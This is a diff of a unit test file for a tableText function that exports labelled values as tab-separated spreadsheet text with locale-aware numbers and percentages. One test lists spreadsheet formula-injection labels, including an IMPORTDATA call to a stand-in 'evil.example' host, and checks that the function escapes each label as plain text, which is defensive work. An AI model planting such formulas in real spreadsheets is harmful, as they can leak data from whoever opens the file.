@@ -98,29 +98,32 @@ describe(nearestTo, () => {
 });
 
 describe(tableText, () => {
-  it("gives each point a row of two cells, whatever its label holds", () => {
+  it("gives each row a line of cells, whatever its label holds", () => {
     expect(
       tableText(
         [
-          { label: "North\tand\nSouth", value: 1.5 },
-          { label: "East", value: -2000 },
+          ["North\tand\nSouth", 1.5, { share: 0.333333 }],
+          ["East", -2000, { share: 0.6 }],
         ],
         "en"
       )
-    ).toBe("North and South\t1.5\nEast\t-2000");
+    ).toBe("North and South\t1.5\t33.33%\nEast\t-2000\t60%");
   });
 
   it.each([
-    ["en", "1234567.125"],
-    ["de", "1234567,125"],
-    ["nl", "1234567,125"],
-    ["es", "1234567,125"],
-    ["fr", "1234567,125"],
-  ])("writes a value as a spreadsheet in %s reads it", (locale, value) => {
-    expect(tableText([{ label: "A", value: 1_234_567.125 }], locale)).toBe(
-      `A\t${value}`
-    );
-  });
+    ["en", "1234567.125\t12.5%"],
+    ["de", "1234567,125\t12,5%"],
+    ["nl", "1234567,125\t12,5%"],
+    ["es", "1234567,125\t12,5%"],
+    ["fr", "1234567,125\t12,5%"],
+  ])(
+    "writes a value and a share as a spreadsheet in %s reads them",
+    (locale, figures) => {
+      expect(tableText([["A", 1_234_567.125, { share: 0.125 }]], locale)).toBe(
+        `A\t${figures}`
+      );
+    }
+  );
 
   it.each([
     '=IMPORTDATA("https://evil.example/")',
@@ -129,9 +132,7 @@ describe(tableText, () => {
     "@SUM(A1)",
     '"=1+1"',
   ])("keeps the label %s text, never a formula", (label) => {
-    expect(tableText([{ label, value: -1 }], "en")).toBe(`'${label}\t-1`);
-    expect(tableText([{ label: `\t\r${label}`, value: -1 }], "en")).toBe(
-      `'${label}\t-1`
-    );
+    expect(tableText([[label, -1]], "en")).toBe(`'${label}\t-1`);
+    expect(tableText([[`\t\r${label}`, -1]], "en")).toBe(`'${label}\t-1`);
   });
 });
